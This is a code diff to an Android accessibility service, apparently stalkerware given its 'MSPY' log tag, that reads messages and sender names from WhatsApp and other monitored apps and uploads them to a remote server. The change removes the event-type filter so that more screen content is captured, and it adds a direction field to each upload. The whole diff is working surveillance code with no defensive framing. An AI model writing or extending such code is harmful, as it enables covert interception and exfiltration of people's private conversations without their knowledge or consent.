@@ -36,38 +36,35 @@ public class AccessibilityCollectorService extends AccessibilityService {
         String pkg = event.getPackageName().toString();
         if (!isMonitored(pkg)) return;
         
-        if (event.getEventType() == AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED ||
-            event.getEventType() == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) {
-            
-            if (event.getText().isEmpty()) return;
-            
-            String messageText = null;
-            for (CharSequence t : event.getText()) {
-                if (t != null && !t.toString().trim().isEmpty()) {
-                    String str = t.toString().trim();
-                    if (!str.equals("Online") && !str.contains("visto por último") && !str.equals("digitando...") && !str.equals("WhatsApp")) {
-                        messageText = str;
-                        break;
-                    }
+        if (event.getText().isEmpty()) return;
+        
+        String messageText = null;
+        for (CharSequence t : event.getText()) {
+            if (t != null && !t.toString().trim().isEmpty()) {
+                String str = t.toString().trim();
+                if (!str.equals("Online") && !str.contains("visto por último") && !str.equals("digitando...") && !str.equals("WhatsApp") && !str.equals("Toque para ver informações do contato")) {
+                    messageText = str;
+                    break;
                 }
             }
-            
-            if (messageText == null || messageText.isEmpty()) return;
-            
-            String sender = extractSender(event);
-            
-            JsonObject payload = new JsonObject();
-            payload.addProperty("app_name", appName(pkg));
-            payload.addProperty("package_name", pkg);
-            payload.addProperty("contact_name", sender);
-            payload.addProperty("sender", sender);
-            payload.addProperty("text_content", messageText);
-            payload.addProperty("timestamp", System.currentTimeMillis());
-            
-            android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + " (" + sender + "): " + messageText);
-            
-            executor.execute(() -> apiClient.sendData("/data/apps", payload));
         }
+        
+        if (messageText == null || messageText.isEmpty()) return;
+        
+        String sender = extractSender(event);
+        
+        JsonObject payload = new JsonObject();
+        payload.addProperty("app_name", appName(pkg));
+        payload.addProperty("package_name", pkg);
+        payload.addProperty("contact_name", sender);
+        payload.addProperty("sender", sender);
+        payload.addProperty("text_content", messageText);
+        payload.addProperty("timestamp", System.currentTimeMillis());
+        payload.addProperty("direction", "incoming");
+        
+        android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + " (" + sender + "): " + messageText);
+        
+        executor.execute(() -> apiClient.sendData("/data/apps", payload));
     }
     
     private String extractSender(AccessibilityEvent event) {
